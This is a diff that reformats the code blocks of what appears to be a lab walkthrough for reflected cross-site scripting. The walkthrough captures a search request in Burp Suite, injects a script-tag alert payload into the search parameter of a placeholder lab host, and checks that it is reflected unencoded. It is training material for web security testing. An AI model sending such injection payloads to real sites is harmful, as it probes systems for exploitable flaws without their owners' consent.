@@ -41,26 +41,20 @@ The response contains the search term inside the results heading.
 
 Using Burp Suite, capture the search request:
 
-~~~http
-GET /?search=test HTTP/2
-Host: <lab-host>
-~~~
+    GET /?search=test HTTP/2
+    Host: <lab-host>
 
 ### Step 3: Inject the Payload
 
 Send the request to Burp Repeater and replace the search value:
 
-~~~http
-GET /?search=<script>alert(1)</script> HTTP/2
-~~~
+    GET /?search=<script>alert(1)</script> HTTP/2
 
 ### Step 4: Verify Execution
 
 The response contains the payload unencoded:
 
-~~~html
-<h1>0 search results for '<script>alert(1)</script>'</h1>
-~~~
+    <h1>0 search results for '<script>alert(1)</script>'</h1>
 
 The browser executes the script and the lab displays the solved confirmation.
 
